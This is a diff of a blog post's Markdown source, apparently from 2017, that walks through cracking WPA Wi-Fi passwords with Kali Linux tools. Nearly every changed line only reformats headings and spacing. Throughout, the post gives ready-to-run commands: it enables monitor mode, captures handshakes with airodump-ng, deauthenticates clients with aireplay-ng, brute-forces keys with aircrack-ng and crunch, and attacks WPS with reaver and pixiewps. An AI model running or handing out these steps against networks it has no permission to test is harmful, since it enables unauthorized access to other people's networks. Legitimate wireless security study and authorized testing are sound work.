@@ -23,10 +23,7 @@ tags:
 
 Learn about [{% include skill.html text="aircrack-ng" %}](https://www.kali.org/tools/aircrack-ng/)
 
-
-# learn 
 ## Common Attack Techniques
-
 
 ### Network Attacks (Educational)
 
@@ -38,15 +35,16 @@ Learn about [{% include skill.html text="aircrack-ng" %}](https://www.kali.org/t
 
 - **{% include skill.html text="bettercap" %}** - Modern Swiss army knife for network attacks. Does {% include skill.html text="ARP spoofing" %}, {% include skill.html text="SSL stripping" %}, {% include skill.html text="packet sniffing" %}, and more. More powerful than individual tools.
 
-
 ### WiFi Security
+
 - **Monitor mode** - Putting your wireless card into monitor mode lets you capture packets without connecting to a network
 - **Packet injection** - Sending crafted packets to trigger responses or crack encryption
 - **WEP/WPA cracking** - Capturing handshakes and brute-forcing passwords
 
+## Initial Setup & Monitor Mode
 
-# Initial Setup & Monitor Mode
 Use these commands to prepare your interface and power up the Wi-Fi card to capture handshakes.
+
 ```bash
 # Get root access
 sudo su
@@ -66,14 +64,13 @@ airmon-ng check kill
 airmon-ng start wlan0
 ```
 
-# Scanning & Capturing Handshake
+## Scanning & Capturing Handshake
 
 Identify your target and deauthenticate users to capture the WPA handshake.
 WE CAN'T DO aircrack-ng until we get handshake. for hacking Wi-Fi we want to reach handshake to get password before using last command
 
+## Need to use <airodump-ng> and <aireplay-ng> and <aircrack-ng>
 
-
-# Need to use <airodump-ng> and <aireplay-ng> and <aircrack-ng>
 ```bash
 # Scan for networks. wlan0mon is the [interface] 
 airodump-ng [interface] 
@@ -93,7 +90,6 @@ airodump-ng -w test --bssid <The BSSID> --essid <The ESSID> --channel <channel n
 # case 3
 airodump-ng -c [channel] –bssid [bssid] -w /root/Desktop/ [interface]
 ```
-
 
 ```bash
 # Open new Terminal, Don't try many channel at the same time leading error.
@@ -118,6 +114,7 @@ aireplay-ng -h <The STATION> <channel read down example: -1> < delay {>=0}:0> -a
 # Case 5
 aireplay-ng –0 2 –a [bssid] –c [STATION bssid] [interface]
 ```
+
 Determine current channel for <mon0/wlan0/wlan0mon>.
 force the operation with --ignore-negative-one or apply a kernel patch.
 Open new Terminal, Don't stop the Station Windows until you have many beacon.
@@ -126,7 +123,7 @@ handshake appears on the top at right side.
 -a <amode>: force attack mode (1/WEP, 2/WPA-PSK)
 About Creating a dictionary > check down for more info.
 
-# Cracking the Password
+## Cracking the Password
 
 Once you see "WPA handshake" in the top right of your terminal, use a dictionary to crack the `.cap` file.
 
@@ -154,13 +151,13 @@ aircrack-ng -a 2 -b <BSSID> -w <wordlist.txt> <capture_file.cap>
 service network-manager restart
 ```
 
-
-# Crunch+aircrack
+## Crunch+aircrack
 
 ```bash
 # Example using crunch for real-time generation
 crunch 8 8 0123456789 | aircrack-ng -a 2 -b <BSSID> -w - <capture_file.cap>
 ```
+
 https://forums.kali.org/showthread.php?18261-Cracking-WPA-key-with-crunch-aircrack-%28almost-fullproof-but-how-speed-things-up%29
 
 The command for aircrack-ng goes as follows: [No need to internet]
@@ -178,22 +175,18 @@ The following command can be used to start Aircrack-ng with input from Crunch:
 
 $crunch 8 8 | aircrack-ng -e [ESSID] -w – [file path to the .cap file]
 
-
 How Long Will It Take?
 
 This process can be relatively slow and tedious. Depending upon the length of your password list, you could be waiting a few minutes to a few days. On my dual core 2.8 gig Intel processor, it's capable of testing a little over 500 passwords per second. That works out to about 1.8 million passwords per hour. Your results will vary.
 
 When the password is found, it'll appear on your screen. Remember, the password file is critical. Try the default password file first and if it's not successful, advance to a larger, more complete password file such as one of these.
 
-
 Others:
 $crunch 8 8 0123456789 | aircrack-ng -a 2 'HOME-TC-FILE-CAP' -e 'ESSID' -b 'HANDSHAKE' -w -
 >http://xiaopan.co/forums/downloads/
 $crunch 0 25 abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789 | aircrack-ng --bssid aa:aa:aa:aa:aa:aa -w- handshakefile.cap
 
-
-
-# WPS Method (Alternative)
+## WPS Method (Alternative)
 
 For routers with WPS enabled, use Reaver or PixieWPS.
 
@@ -207,10 +200,7 @@ pixiewps -e <pke> -r <pkr> -s <hash1> -z <hash2> -a <authkey> -n <enonce> -m <rn
 
 ```
 
-
-
 ---
-
 
 ```bash
 # aircrack-ng -a2 -b C4:6E:1F:7A:A3:1A -w /root/wpa.txt
@@ -231,8 +221,7 @@ Opening /root/Desktop/hack_wifi/wpa2psk-01.cap
 No valid WPA handshakes found.
 ```
 
-
-Watch the Video (it was taken down by YouTube years ago): 
+Watch the Video (it was taken down by YouTube years ago):
 
 <video width="100%" height="auto" controls preload="metadata" style="max-width: 800px;">
   <source src="{{ base_path }}/files/posts/2017-03-14-Hack-WiFi-using-(Kali-Linux-2.0)/Hack WiFi by (Kali Linux 2.0) 100%25 - YouTube.mp4" type="video/mp4">
